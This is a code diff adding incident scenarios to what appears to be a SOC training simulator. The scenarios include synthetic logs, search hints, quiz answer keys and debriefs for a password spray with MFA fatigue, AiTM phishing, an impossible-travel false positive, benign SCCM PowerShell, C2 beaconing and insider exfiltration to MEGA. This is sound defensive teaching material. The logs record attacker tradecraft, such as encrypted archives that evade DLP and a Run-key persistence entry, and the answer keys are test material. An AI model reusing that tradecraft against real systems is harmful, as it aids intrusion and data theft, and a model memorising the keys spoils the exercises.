+      else out.push({ _time: t, index: 'vpn', sourcetype: 'pan:globalprotect', host: 'vpn-us-east', user: u, src_ip: '203.0.113.77', action: 'failure', reason: ID[u] ? 'invalid password' : 'unknown user', gateway: 'vpn-us-east', client: 'GlobalProtect 6.2.1 Linux' });
+    });
+    const m = T('2026-11-24 02:31:10');
+    for (let i = 0; i < 5; i++) out.push({ _time: m + i * 75000, index: 'mfa', sourcetype: 'duo:authentication', host: 'duo', user: 'jmartin', result: 'denied', reason: 'user_rejected_push', factor: 'duo_push', application: 'GlobalProtect VPN', src_ip: '203.0.113.77', device: 'iPhone 14 (jmartin)' });
+    out.push({ _time: T('2026-11-24 02:38:02'), index: 'mfa', sourcetype: 'duo:authentication', host: 'duo', user: 'jmartin', result: 'approved', reason: 'user_approved_push', factor: 'duo_push', application: 'GlobalProtect VPN', src_ip: '203.0.113.77', device: 'iPhone 14 (jmartin)' });
+    out.push({ _time: T('2026-11-24 02:38:05'), index: 'vpn', sourcetype: 'pan:globalprotect', host: 'vpn-us-east', user: 'jmartin', src_ip: '203.0.113.77', action: 'success', reason: 'tunnel established', gateway: 'vpn-us-east', assigned_ip: '10.200.4.18', client: 'GlobalProtect 6.2.1 Linux' });
+    for (let d = 20; d <= 23; d++) out.push({ _time: T(`2026-11-${d} 08:0${d - 19}:12`), index: 'vpn', sourcetype: 'pan:globalprotect', host: 'vpn-us-east', user: 'jmartin', src_ip: '198.51.100.10', action: 'success', reason: 'tunnel established', gateway: 'vpn-us-east', assigned_ip: '10.200.3.' + (40 + d), client: 'GlobalProtect 6.2.1 Windows' });
+    for (let d = 20; d <= 23; d++) out.push({ _time: T(`2026-11-${d} 08:0${d - 19}:20`), index: 'mfa', sourcetype: 'duo:authentication', host: 'duo', user: 'jmartin', result: 'approved', reason: 'user_approved_push', factor: 'duo_push', application: 'GlobalProtect VPN', src_ip: '198.51.100.10', device: 'iPhone 14 (jmartin)' });
+    out.push({ _time: T('2026-11-24 02:05:41'), index: 'vpn', sourcetype: 'pan:globalprotect', host: 'vpn-us-east', user: 'mjohnson', src_ip: '198.51.100.61', action: 'success', reason: 'tunnel established', gateway: 'vpn-us-east', assigned_ip: '10.200.4.9', client: 'GlobalProtect 6.2.1 Windows' });
+    for (let i = 1; i <= 40; i++) out.push({ _time: T('2026-11-24 02:41:00') + i * 1500, index: 'firewall', sourcetype: 'pan:traffic', host: 'NW-FW01', src_ip: '10.200.4.18', dest_ip: '10.10.30.' + i, dest_port: 445, protocol: 'tcp', action: i % 3 ? 'allowed' : 'denied', rule: 'VPN-to-Internal', app: 'ms-ds-smb' });
+    return out.concat(noise(101, T('2026-11-24 01:30:00'), T('2026-11-24 03:30:00'), 60));
+  },
+  hints: ['Start with the VPN data: index=vpn src_ip=203.0.113.77 | stats count by user, action', 'Look at MFA activity for any account that passed primary auth: index=mfa user=jmartin | table _time result reason src_ip', 'What did the new VPN session do? Find the assigned_ip, then: index=firewall src_ip=10.200.4.18 | stats count by dest_port, action'],
+  questions: [
+    { q: 'Which user account was compromised?', type: 'text', answers: ['jmartin'] },
+    { q: 'How many MFA push requests did the user DENY before approving one?', type: 'num', min: 5, max: 5 },
+    { q: 'Which MITRE ATT&CK technique describes how MFA was bypassed?', type: 'mc', options: ['T1111 - Multi-Factor Authentication Interception', 'T1621 - Multi-Factor Authentication Request Generation', 'T1556 - Modify Authentication Process', 'T1539 - Steal Web Session Cookie'], answer: 1 },
+    { q: 'What internal IP was assigned to the attacker VPN session?', type: 'text', answers: ['10.200.4.18'] },
+    { q: 'What did the attacker do after connecting?', type: 'mc', options: ['Nothing - session idle', 'SMB (445) scanning of internal file server subnet', 'RDP brute force against DCs', 'Downloaded a VPN client update'], answer: 1 },
+  ],
+  verdict: 'TP',
+  debrief: 'A password spray (T1110.003) from 203.0.113.77 tried 18 usernames in 3 rounds ~10 minutes apart (low-and-slow to avoid lockout). jmartin\'s password worked on round 3. The attacker then spammed Duo pushes (MFA fatigue, T1621): 5 denials, then an approval at 02:38. Note the client changed from Windows to Linux and the source IP is not jmartin\'s normal Atlanta IP (198.51.100.10). The session (10.200.4.18) immediately began SMB discovery against 10.10.30.0/24. Response: terminate the VPN session, disable/reset jmartin, revoke tokens, block 203.0.113.77, contact the user (they approved a push at 2:38 AM), hunt the SMB targets, and push number-matching MFA.',
+});
+
+// S2 Phishing -> AiTM -> inbox rule
+SCENARIOS.push({
+  id: 'INC-26-1102', title: 'User Reported Phishing - Password Expiry Lure', rule: 'Email - User Reported Phish (Report Message add-in)', severity: 'High', difficulty: 'Beginner', time: T('2026-11-24 08:44:00'),
+  description: "Hannah Lee (HR) reported a suspicious 'password expiry' email. Determine the scope of the campaign, who interacted with it, and whether any account was compromised.",
+  entities: { 'Reporter': 'hlee', 'Sender': 'it-support@micr0soft-helpdesk.com', 'Subject': 'Action Required: Password Expires Today' },
+  events() {
+    const out = [], rec = ['kobrien', 'agarcia', 'hlee', 'jmartin', 'sthompson', 'emurphy', 'pwilliams', 'nkim', 'mjohnson'];
+    rec.forEach((u, i) => out.push({ _time: T('2026-11-24 08:02:00') + i * 4000, index: 'email', sourcetype: 'o365:messagetrace', host: 'exchangeonline', sender: 'it-support@micr0soft-helpdesk.com', recipient: u + '@' + DOM, subject: 'Action Required: Password Expires Today', sender_ip: '198.51.100.200', spf: 'softfail', dkim: 'none', dmarc: 'fail', delivery: 'Delivered', url: 'http://micr0soft-helpdesk.com/owa/login.php', attachment: 'none' }));
+    const r = rng(22);
+    for (let i = 0; i < 25; i++) { const a = pick(r, IDENTITY), b = pick(r, IDENTITY); out.push({ _time: T('2026-11-24 07:30:00') + Math.floor(r() * 7200000), index: 'email', sourcetype: 'o365:messagetrace', host: 'exchangeonline', sender: a.user + '@' + DOM, recipient: b.user + '@' + DOM, subject: pick(r, ['Re: Q4 forecast', 'Team lunch Friday', 'Updated pricing timeline', 'FW: Audit prep checklist', 'Meeting notes']), sender_ip: '40.107.22.' + Math.floor(r() * 200), spf: 'pass', dkim: 'pass', dmarc: 'pass', delivery: 'Delivered', url: 'none', attachment: 'none' }); }
+    const px = (t, u, m, st, act, cat, bo, uri) => ({ _time: T(t), index: 'proxy', sourcetype: 'zscaler:web', host: 'zscaler', user: u, src_ip: ID[u].ip, src_host: ID[u].host, url: 'http://micr0soft-helpdesk.com' + uri, dest_host: 'micr0soft-helpdesk.com', http_method: m, status: st, action: act, category: cat, bytes_out: bo, bytes_in: 18233, user_agent: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) Edge/131.0' });
+    out.push(px('2026-11-24 08:14:22', 'kobrien', 'GET', 200, 'allowed', 'Newly Registered Domains', 612, '/owa/login.php'));
+    out.push(px('2026-11-24 08:21:05', 'agarcia', 'GET', 200, 'allowed', 'Newly Registered Domains', 598, '/owa/login.php'));
+    out.push(px('2026-11-24 08:22:17', 'agarcia', 'POST', 302, 'allowed', 'Newly Registered Domains', 1843, '/owa/login.php'));
+    out.push(px('2026-11-24 08:22:19', 'agarcia', 'GET', 200, 'allowed', 'Newly Registered Domains', 702, '/owa/mfa.php'));
+    out.push(px('2026-11-24 08:22:58', 'agarcia', 'POST', 302, 'allowed', 'Newly Registered Domains', 1220, '/owa/mfa.php'));
+    out.push(px('2026-11-24 08:40:31', 'hlee', 'GET', 403, 'blocked', 'Phishing', 590, '/owa/login.php'));
+    out.push({ _time: T('2026-11-24 07:55:10'), index: 'azuread', sourcetype: 'azure:aad:signin', host: 'entra', user: 'agarcia@' + DOM, src_ip: '192.0.2.10', location: 'Atlanta, GA, US', app: 'Office 365 Exchange Online', result: 'success', device: 'WS-FIN-015 (compliant)', mfa_result: 'MFA completed - Authenticator', risk: 'none', user_agent: 'Mozilla/5.0 (Windows NT 10.0) Edge/131.0' });
+    out.push({ _time: T('2026-11-24 09:05:44'), index: 'azuread', sourcetype: 'azure:aad:signin', host: 'entra', user: 'agarcia@' + DOM, src_ip: '198.51.100.23', location: 'Amsterdam, NL', app: 'Office 365 Exchange Online', result: 'success', device: 'unregistered', mfa_result: 'Previously satisfied (token)', risk: 'high - anomalous token', user_agent: 'Mozilla/5.0 (X11; Linux x86_64) Firefox/120.0' });
+    out.push({ _time: T('2026-11-24 09:07:12'), index: 'o365', sourcetype: 'o365:management:activity', host: 'exchangeonline', user: 'agarcia@' + DOM, Operation: 'New-InboxRule', src_ip: '198.51.100.23', RuleName: '..', Parameters: 'SubjectContainsWords=invoice;payment;wire; MoveToFolder=RSS Subscriptions; MarkAsRead=True' });
+    out.push({ _time: T('2026-11-24 09:09:40'), index: 'o365', sourcetype: 'o365:management:activity', host: 'exchangeonline', user: 'agarcia@' + DOM, Operation: 'MailItemsAccessed', src_ip: '198.51.100.23', RuleName: 'n/a', Parameters: 'Folder=Inbox; Items=214' });
+    for (let i = 0; i < 6; i++) { const u = pick(r, IDENTITY); out.push({ _time: T('2026-11-24 07:40:00') + Math.floor(r() * 5400000), index: 'azuread', sourcetype: 'azure:aad:signin', host: 'entra', user: u.user + '@' + DOM, src_ip: '192.0.2.10', location: 'Atlanta, GA, US', app: 'Microsoft Teams', result: 'success', device: u.host + ' (compliant)', mfa_result: 'MFA completed - Authenticator', risk: 'none', user_agent: 'Mozilla/5.0 (Windows NT 10.0) Teams/24295' }); }
+    return out.concat(noise(202, T('2026-11-24 07:30:00'), T('2026-11-24 09:30:00'), 70, ['proxy', 'dns']));
+  },
+  hints: ['Scope the campaign: index=email sender=*micr0soft* | stats count by recipient', 'Who visited the URL? index=proxy dest_host=micr0soft-helpdesk.com | table _time user http_method url status action', 'Check sign-ins and mailbox activity for anyone who submitted a form: index=azuread user=agarcia* and index=o365 user=agarcia*'],
+  questions: [
+    { q: 'How many recipients received the phishing email?', type: 'num', min: 9, max: 9 },
+    { q: 'How many unique users attempted to visit the phishing URL (including blocked)?', type: 'num', min: 3, max: 3 },
+    { q: 'Which user submitted credentials (HTTP POST) to the phishing site?', type: 'text', answers: ['agarcia', 'agarcia@northwind-industries.example', 'ana garcia'] },
+    { q: 'From what IP did the attacker sign into the compromised mailbox?', type: 'text', answers: ['198.51.100.23'] },
+    { q: 'What post-compromise action did the attacker take in the mailbox?', type: 'mc', options: ['Enabled mailbox forwarding to Gmail', 'Created a hidden inbox rule moving invoice/payment emails to RSS Subscriptions', 'Deleted the mailbox', 'Registered a new MFA device'], answer: 1 },
+  ],
+  verdict: 'TP',
+  debrief: 'Nine users received a typosquat lure with failing SPF/DMARC. Three users clicked: kobrien (GET only), hlee (blocked after the category updated), and agarcia, who POSTed to login.php and then mfa.php. That pattern points to an adversary-in-the-middle (AiTM) kit capturing the password and the session token. At 09:05 the attacker replayed the token from 198.51.100.23 (Amsterdam, unregistered device, "Previously satisfied (token)"), created an inbox rule to hide invoice/payment emails (T1564.008, BEC setup), and read 214 messages. Response: revoke agarcia\'s sessions/refresh tokens, reset the password, remove the inbox rule, purge the email from all mailboxes, block the domain/IP, alert AP to watch for payment-change fraud, and check kobrien\'s account too.',
+});
+
+// S3 Impossible travel FP
+SCENARIOS.push({
+  id: 'INC-26-1103', title: 'Impossible Travel - Atlanta to Frankfurt in 39 Minutes', rule: 'Identity - Impossible Travel (Entra ID sign-ins)', severity: 'Medium', difficulty: 'Intermediate', time: T('2026-11-23 10:45:00'),
+  description: 'rpatel signed in from Atlanta, GA and then from Frankfurt, DE 39 minutes later. The implied travel speed is over 8,000 km/h. Find out whether this is a compromised identity.',
+  entities: { 'User': 'rpatel@' + DOM, 'IP 1': '198.51.100.44 (Atlanta)', 'IP 2': '192.0.2.50 (Frankfurt)' },
+  events() {
+    const out = [], u = 'rpatel@' + DOM;
+    out.push({ _time: T('2026-11-23 10:02:13'), index: 'azuread', sourcetype: 'azure:aad:signin', host: 'entra', user: u, src_ip: '198.51.100.44', location: 'Atlanta, GA, US', app: 'Microsoft Teams', result: 'success', device: 'NW-LT-0391 (compliant, Entra joined)', device_id: 'a3f1-77c2-0391', mfa_result: 'MFA completed - Authenticator', risk: 'none' });
+    out.push({ _time: T('2026-11-23 10:41:50'), index: 'azuread', sourcetype: 'azure:aad:signin', host: 'entra', user: u, src_ip: '192.0.2.50', location: 'Frankfurt, DE', app: 'SharePoint Online', result: 'success', device: 'NW-LT-0391 (compliant, Entra joined)', device_id: 'a3f1-77c2-0391', mfa_result: 'Previously satisfied (PRT)', risk: 'medium - atypical travel' });
+    out.push({ _time: T('2026-11-23 11:15:02'), index: 'azuread', sourcetype: 'azure:aad:signin', host: 'entra', user: u, src_ip: '192.0.2.50', location: 'Frankfurt, DE', app: 'Office 365 Exchange Online', result: 'success', device: 'NW-LT-0391 (compliant, Entra joined)', device_id: 'a3f1-77c2-0391', mfa_result: 'Previously satisfied (PRT)', risk: 'none' });
+    out.push({ _time: T('2026-11-23 10:38:31'), index: 'vpn', sourcetype: 'pan:globalprotect', host: 'vpn-eu-fra', user: 'rpatel', src_ip: '198.51.100.44', action: 'success', reason: 'tunnel established', gateway: 'vpn-eu-fra', gateway_selection: 'auto (lowest latency probe)', assigned_ip: '10.210.8.33', client: 'GlobalProtect 6.2.1 Windows', host_id: 'NW-LT-0391' });
+    for (let d = 18; d <= 22; d++) out.push({ _time: T(`2026-11-${d} 08:3${d % 10}:00`), index: 'vpn', sourcetype: 'pan:globalprotect', host: 'vpn-us-east', user: 'rpatel', src_ip: '198.51.100.44', action: 'success', reason: 'tunnel established', gateway: 'vpn-us-east', gateway_selection: 'auto (lowest latency probe)', assigned_ip: '10.200.5.' + d, client: 'GlobalProtect 6.2.1 Windows', host_id: 'NW-LT-0391' });
+    ['sthompson', 'kobrien', 'cdavis'].forEach((x, i) => out.push({ _time: T('2026-11-23 09:10:00') + i * 600000, index: 'vpn', sourcetype: 'pan:globalprotect', host: 'vpn-eu-fra', user: x, src_ip: '198.51.100.' + (70 + i), action: 'success', reason: 'tunnel established', gateway: 'vpn-eu-fra', gateway_selection: 'auto (lowest latency probe)', assigned_ip: '10.210.8.' + (10 + i), client: 'GlobalProtect 6.2.1 Windows', host_id: ID[x].host }));
+    out.push({ _time: T('2026-11-23 10:39:00'), index: 'edr', sourcetype: 'defender:device', host: 'NW-LT-0391', user: 'rpatel', event: 'DeviceHeartbeat', public_ip: '198.51.100.44', geo: 'Atlanta, GA, US', health: 'Active', av_status: 'Up to date' });
+    return out.concat(noise(303, T('2026-11-23 09:30:00'), T('2026-11-23 11:30:00'), 50));
+  },
+  hints: ['Compare the two sign-ins in detail: index=azuread user=rpatel* | table _time src_ip location device device_id mfa_result', 'Who owns 192.0.2.50? Try index=threatintel indicator=192.0.2.50 or index=assets ip=192.0.2.50', 'What was rpatel doing on VPN at 10:38? index=vpn user=rpatel | table _time src_ip gateway gateway_selection ... then check index=itsm for known VPN issues'],
+  questions: [
+    { q: 'Who owns the Frankfurt IP 192.0.2.50?', type: 'mc', options: ['A hosting/VPS provider', 'A Tor exit node', 'Northwind Industries (corporate egress for vpn-eu-fra)', 'Unknown/residential ISP'], answer: 2 },
+    { q: 'Which VPN gateway did rpatel connect to at 10:38?', type: 'text', answers: ['vpn-eu-fra'] },
+    { q: 'What device name was used for BOTH sign-ins?', type: 'text', answers: ['nw-lt-0391'] },
+    { q: 'What ITSM record explains the root cause?', type: 'text', answers: ['prb0004410'] },
+    { q: 'Best follow-up action?', type: 'mc', options: ['Disable rpatel and force a password reset', 'Close as FP; add corporate egress IPs to the impossible-travel exclusion list and link to PRB0004410', 'Escalate to Tier 3 for forensics on NW-LT-0391', 'Block 192.0.2.50 at the firewall'], answer: 1 },
+  ],
+  verdict: 'FP',
+  debrief: 'The "Frankfurt" sign-in came from Northwind\'s own Frankfurt egress (192.0.2.50). rpatel\'s laptop (same device_id, compliant, PRT-based SSO) was still in Atlanta: the VPN source IP was his home IP 198.51.100.44, and the Defender heartbeat geolocates to Atlanta. GlobalProtect auto-selected vpn-eu-fra because of the known issue PRB0004410 caused by CHG0046011, and other US users show the same pattern. No travel happened, so the detection logic produced a false positive. Fix: exclude corporate egress ranges from geo-velocity analytics, or enrich them before alerting.',
+});
+
+// S4 Encoded PowerShell via SCCM (BTP)
+const S4_SCRIPT = "Get-CimInstance Win32_Product | Select-Object Name,Version,Vendor | Export-Csv \\\\NW-SCCM01\\Inventory$\\$env:COMPUTERNAME.csv -NoTypeInformation";
+SCENARIOS.push({
+  id: 'INC-26-1104', title: 'Encoded PowerShell Executed on 40 Workstations', rule: 'Endpoint - PowerShell -EncodedCommand Execution (Multiple Hosts)', severity: 'Medium', difficulty: 'Intermediate', time: T('2026-11-24 03:06:00'),
+  description: 'PowerShell with -EncodedCommand and -ExecutionPolicy Bypass ran on 40 workstations within 5 minutes. Widespread encoded PowerShell can indicate malware deployment or lateral movement, and it can also be IT automation. Decide which this is.',
+  entities: { 'Hosts': '40 workstations', 'Process': 'powershell.exe', 'Account': 'NT AUTHORITY\\SYSTEM' },
+  events() {
+    const out = [], r = rng(44), enc = b64utf16(S4_SCRIPT);
+    for (let i = 1; i <= 40; i++) {
+      const h = 'WS-' + pick(r, ['CUS', 'FIN', 'ENG', 'HR', 'OPS', 'MKT']) + '-' + String(100 + i * 3).padStart(3, '0'), t = T('2026-11-24 03:00:00') + Math.floor(r() * 300000);
+      out.push({ _time: t, index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 1, Image: 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe', CommandLine: 'powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand ' + enc, ParentImage: 'C:\\Windows\\CCM\\CcmExec.exe', User: 'NT AUTHORITY\\SYSTEM', Signed: 'true' });
+      out.push({ _time: t + 1200, index: 'powershell', sourcetype: 'WinEventLog:Microsoft-Windows-PowerShell/Operational', host: h, EventCode: 4104, signature: 'Script block logging', ScriptBlockText: S4_SCRIPT, User: 'NT AUTHORITY\\SYSTEM' });
+      out.push({ _time: t + 3500, index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 3, Image: 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe', dest_ip: '10.10.1.15', dest_host: 'NW-SCCM01', dest_port: 445, User: 'NT AUTHORITY\\SYSTEM' });
+    }
+    return out.concat(noise(404, T('2026-11-24 02:30:00'), T('2026-11-24 03:30:00'), 40));
+  },
+  hints: ['What launched PowerShell? index=edr EventCode=1 Image=*powershell.exe | stats count by ParentImage User', 'Decode the -EncodedCommand (UTF-16LE Base64) with the Tools tab, or read script block logs: index=powershell EventCode=4104 | stats count by ScriptBlockText', 'Check for an approved change around 02:00-05:00: index=itsm SCCM'],
+  questions: [
+    { q: 'What parent process launched the PowerShell commands (file name)?', type: 'text', answers: ['ccmexec.exe', 'c:\\windows\\ccm\\ccmexec.exe'] },
+    { q: 'What does the decoded script do?', type: 'mc', options: ['Downloads a payload from the internet', 'Dumps LSASS memory', 'Collects installed software inventory and writes CSV to an SCCM share', 'Disables Windows Defender'], answer: 2 },
+    { q: 'Which server received the output (hostname)?', type: 'text', answers: ['nw-sccm01'] },
+    { q: 'Which change record authorizes this activity?', type: 'text', answers: ['chg0045821'] },
+  ],
+  verdict: 'BTP',
+  debrief: 'The parent is CcmExec.exe (the SCCM/MECM client) running as SYSTEM. The decoded command, also visible in 4104 script block logs, is a software inventory query that writes a CSV to \\\\NW-SCCM01\\Inventory$. The only network traffic is SMB to NW-SCCM01, and CHG0045821 approved exactly this deployment for the 02:00-05:00 window. The detection worked as designed (real encoded PowerShell, many hosts) and the activity is authorized, so this is a Benign True Positive. Recommend asking Endpoint Engineering to use signed scripts and not -EncodedCommand, or suppress on ParentImage=CcmExec.exe with a known script hash.',
+});
+
+// S5 C2 beaconing
+SCENARIOS.push({
+  id: 'INC-26-1105', title: 'Periodic Beaconing to Newly Registered Domain', rule: 'Network - Beaconing Detected (Low Variance Interval)', severity: 'High', difficulty: 'Intermediate', time: T('2026-11-24 09:45:00'),
+  description: 'Host WS-FIN-022 is making highly regular outbound connections to cdn-update-check.xyz. Find the responsible process, how it got there, and whether it persists.',
+  entities: { 'Host': 'WS-FIN-022 (10.10.13.22)', 'Domain': 'cdn-update-check.xyz', 'User': 'lchen' },
+  events() {
+    const out = [], r = rng(55), ip = '10.10.13.22', h = 'WS-FIN-022', exe = 'C:\\Users\\lchen\\AppData\\Roaming\\Microsoft\\updater.exe';
+    out.push({ _time: T('2026-11-24 08:47:10'), index: 'email', sourcetype: 'o365:messagetrace', host: 'exchangeonline', sender: 'billing@acme-supplies-portal.com', recipient: 'lchen@' + DOM, subject: 'Overdue Invoice #88231 - Final Notice', sender_ip: '203.0.113.9', spf: 'pass', dkim: 'none', dmarc: 'none', delivery: 'Delivered', url: 'none', attachment: 'Invoice_88231.xlsm' });
+    out.push({ _time: T('2026-11-24 08:50:33'), index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 1, Image: 'C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE', CommandLine: '"EXCEL.EXE" /dde "C:\\Users\\lchen\\Downloads\\Invoice_88231.xlsm"', ParentImage: 'C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE', User: 'NORTHWIND\\lchen', Signed: 'true' });
+    out.push({ _time: T('2026-11-24 08:51:02'), index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 11, Image: 'C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE', TargetFilename: exe, User: 'NORTHWIND\\lchen' });
+    out.push({ _time: T('2026-11-24 08:51:05'), index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 1, Image: exe, CommandLine: exe + ' --silent', ParentImage: 'C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE', User: 'NORTHWIND\\lchen', Signed: 'false', Hashes: 'SHA256=9F2C4D1A77B0E3C58A1D6E2F0B4C7A99D3E1F5A2C6B8D0E4F7A1B3C5D7E9F0A2' });
+    out.push({ _time: T('2026-11-24 08:52:40'), index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 13, Image: exe, TargetObject: 'HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\MSUpdater', Details: exe + ' --silent', User: 'NORTHWIND\\lchen' });
+    let t = T('2026-11-24 09:00:00');
+    for (let i = 0; i < 90; i++) {
+      out.push({ _time: t, index: 'dns', sourcetype: 'ms:dns', host: 'NW-DC01', src_ip: ip, query: 'cdn-update-check.xyz', record_type: 'A', answer: '203.0.113.145', reply_code: 'NOERROR' });
+      out.push({ _time: t + 150, index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 3, Image: exe, dest_ip: '203.0.113.145', dest_port: 443, User: 'NORTHWIND\\lchen' });
+      out.push({ _time: t + 300, index: 'proxy', sourcetype: 'zscaler:web', host: 'zscaler', user: 'lchen', src_ip: ip, src_host: h, url: 'https://cdn-update-check.xyz/api/v2/ping', dest_host: 'cdn-update-check.xyz', http_method: 'POST', status: 200, action: 'allowed', category: 'Newly Registered Domains', bytes_out: 510 + Math.floor(r() * 8), bytes_in: 128, user_agent: 'Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 6.1)' });
+      t += (60 + Math.floor(r() * 7) - 3) * 1000;
+    }
+    return out.concat(noise(505, T('2026-11-24 08:30:00'), T('2026-11-24 10:40:00'), 80));
+  },
+  hints: ['Measure the interval: index=dns query=cdn-update-check.xyz | sort _time | delta _time as gap | stats avg(gap) min(gap) max(gap)', 'Which process talks to 203.0.113.145? index=edr dest_ip=203.0.113.145 | stats count by host Image', 'Trace the process lineage and persistence: index=edr host=WS-FIN-022 updater.exe | table _time EventCode Image ParentImage TargetFilename TargetObject'],
+  questions: [
+    { q: 'What is the file name of the beaconing process?', type: 'text', answers: ['updater.exe'] },
+    { q: 'Approximate beacon interval in seconds?', type: 'num', min: 57, max: 63 },
+    { q: 'What process created/launched it?', type: 'text', answers: ['excel.exe'] },
+    { q: 'What was the original delivery vector (attachment name)?', type: 'text', answers: ['invoice_88231.xlsm'] },
+    { q: 'What persistence mechanism was used?', type: 'mc', options: ['Scheduled Task (T1053.005)', 'Registry Run Key (T1547.001)', 'New Service (T1543.003)', 'WMI Event Subscription (T1546.003)'], answer: 1 },
+  ],
+  verdict: 'TP',
+  debrief: 'lchen received Invoice_88231.xlsm from a lookalike vendor domain. The Excel macro dropped an unsigned updater.exe in %AppData%, launched it, and set HKCU Run key "MSUpdater" for persistence. Since 09:00 it has beaconed about every 60s (±3s jitter) to cdn-update-check.xyz / 203.0.113.145, a domain registered 3 days ago, using a fixed ~512-byte POST and an outdated MSIE 8 user agent. This is command and control over HTTPS (T1071.001). Response: isolate WS-FIN-022, collect the binary and memory, block the domain/IP, hunt the hash and domain across the estate, purge the email, and reset lchen\'s credentials.',
+});
+
+// S6 Insider exfil
+SCENARIOS.push({
+  id: 'INC-26-1106', title: 'Large Upload to Personal Cloud Storage', rule: 'DLP/Proxy - Upload > 1GB to Online Storage Category', severity: 'High', difficulty: 'Intermediate', time: T('2026-11-23 19:25:00'),
+  description: 'A finance workstation uploaded several gigabytes to a personal cloud storage service after business hours. Figure out what was taken, by whom, and whether there are aggravating factors.',
+  entities: { 'User': 'dkowalski', 'Host': 'WS-FIN-007', 'Category': 'Online Storage' },
+  events() {
+    const out = [], u = 'dkowalski', ip = '10.10.13.7', h = 'WS-FIN-007', r = rng(66);
+    const files = ['Customer_Price_List_2027.xlsx', 'Pricing_Strategy_CONFIDENTIAL.docx', 'Large_Commercial_Customer_List.xlsx', 'Plant_Asset_Register.xlsx', 'Sales_Forecast_Model_v12.xlsm', 'Supplier_Contracts_Q1.xlsx'];
+    files.forEach((f, i) => out.push({ _time: T('2026-11-23 17:40:00') + i * 240000, index: 'dlp', sourcetype: 'purview:dlp', host: 'purview', user: u, src_host: h, file_name: f, file_path: '\\\\NW-FS-FIN01\\Pricing\\' + f, policy: 'Confidential - Financial / Pricing', activity: 'FileCopiedToLocal', action: 'audit' }));
+    out.push({ _time: T('2026-11-23 18:12:44'), index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 1, Image: 'C:\\Program Files\\7-Zip\\7z.exe', CommandLine: '"C:\\Program Files\\7-Zip\\7z.exe" a -p****** -mhe=on C:\\Users\\dkowalski\\Documents\\backup.7z C:\\Users\\dkowalski\\Documents\\Pricing\\*', ParentImage: 'C:\\Windows\\explorer.exe', User: 'NORTHWIND\\dkowalski', Signed: 'true' });
+    out.push({ _time: T('2026-11-23 18:19:02'), index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 11, Image: 'C:\\Program Files\\7-Zip\\7z.exe', TargetFilename: 'C:\\Users\\dkowalski\\Documents\\backup.7z', User: 'NORTHWIND\\dkowalski', file_size: 4404019200 });
+    out.push({ _time: T('2026-11-23 18:28:10'), index: 'proxy', sourcetype: 'zscaler:web', host: 'zscaler', user: u, src_ip: ip, src_host: h, url: 'https://mega.nz/login', dest_host: 'mega.nz', http_method: 'GET', status: 200, action: 'allowed', category: 'Online Storage', bytes_out: 820, bytes_in: 98211, user_agent: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0' });
+    for (let i = 0; i < 12; i++) out.push({ _time: T('2026-11-23 18:30:00') + i * 250000 + Math.floor(r() * 9000), index: 'proxy', sourcetype: 'zscaler:web', host: 'zscaler', user: u, src_ip: ip, src_host: h, url: 'https://gfs208n141.userstorage.mega.co.nz/ul/' + Math.floor(r() * 1e9).toString(36), dest_host: 'gfs208n141.userstorage.mega.co.nz', http_method: 'POST', status: 200, action: 'allowed', category: 'Online Storage', bytes_out: 367001600, bytes_in: 312, user_agent: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0' });
+    out.push({ _time: T('2026-11-23 19:21:40'), index: 'edr', sourcetype: 'sysmon', host: h, EventCode: 23, Image: 'C:\\Windows\\explorer.exe', TargetFilename: 'C:\\Users\\dkowalski\\Documents\\backup.7z', User: 'NORTHWIND\\dkowalski', signature: 'FileDelete' });
+    out.push({ _time: T('2026-11-23 17:31:00'), index: 'wineventlog', sourcetype: 'WinEventLog:Security', host: 'NW-DC01', EventCode: 4624, signature: 'An account was successfully logged on', Account_Name: u, Logon_Type: 2, Source_Network_Address: ip, Workstation_Name: h, Authentication_Package: 'Kerberos' });
+    return out.concat(noise(606, T('2026-11-23 17:00:00'), T('2026-11-23 20:00:00'), 70));
+  },
+  hints: ['Quantify the uploads: index=proxy user=dkowalski http_method=POST | stats count sum(bytes_out) as total by dest_host', 'What data was staged before upload? index=dlp user=dkowalski and index=edr host=WS-FIN-007 | table _time EventCode CommandLine TargetFilename', 'Context matters for insider cases: index=hr user=dkowalski'],
+  questions: [
+    { q: 'Which cloud storage service received the data?', type: 'text', answers: ['mega', 'mega.nz', 'mega.co.nz', 'gfs208n141.userstorage.mega.co.nz'] },
+    { q: 'How many upload (POST) requests were made to the storage service?', type: 'num', min: 12, max: 12 },
+    { q: 'What was the name of the archive created before upload?', type: 'text', answers: ['backup.7z'] },
+    { q: 'What HR context raises the risk of this event?', type: 'mc', options: ['User was recently promoted', 'User submitted resignation on 2026-11-21', 'User is on PTO', 'User is a new hire'], answer: 1 },
+    { q: 'What anti-forensic step did the user take?', type: 'mc', options: ['Cleared Windows event logs', 'Deleted the local archive after uploading', 'Disabled the EDR agent', 'Used Tor Browser'], answer: 1 },
+  ],
+  verdict: 'TP',
+  debrief: 'Two days after resigning, dkowalski copied six Confidential financial and pricing files from \\\\NW-FS-FIN01\\Pricing and created a password-protected, header-encrypted archive (7z -p -mhe=on, which defeats DLP inspection). She then uploaded about 4.4 GB to MEGA in 12 POSTs after hours and deleted the local archive. This is Exfiltration to Cloud Storage (T1567.002) with archiving (T1560.001). Response: follow the insider-risk process with HR and Legal (do not tip off the user), preserve evidence, suspend access, block personal cloud storage uploads for Finance, and ask MEGA for preservation through Legal.',
+});
+
